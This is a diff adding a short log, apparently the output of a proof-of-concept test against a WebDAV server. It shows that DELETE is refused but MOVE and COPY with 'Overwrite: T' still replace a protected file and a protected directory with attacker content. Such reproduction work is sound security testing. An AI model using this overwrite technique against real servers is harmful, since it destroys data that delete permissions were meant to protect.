@@ -1,0 +1,9 @@
+exit code 0
+[setup] victim file /victim_c0d34841.txt and dir /victimdir_c0d34841/inner.txt exist
+[control] WebDAV DELETE file -> 403, DELETE dir -> 403
+[control] OK: no-delete holds for DELETE
+[gap1] MOVE /junk1_c0d34841.txt -> /victim_c0d34841.txt (Overwrite: T) -> 204
+[gap1] victim now: 200 b'attacker'
+[gap2] COPY /junk2_c0d34841.txt -> /victimdir_c0d34841 (Overwrite: T) -> 204
+[gap2] WebDAV GET /victimdir_c0d34841/inner.txt -> 404; HTTP body b''; /victimdir_c0d34841 is now a file: 200 b'attacker'
+PROOF: OK
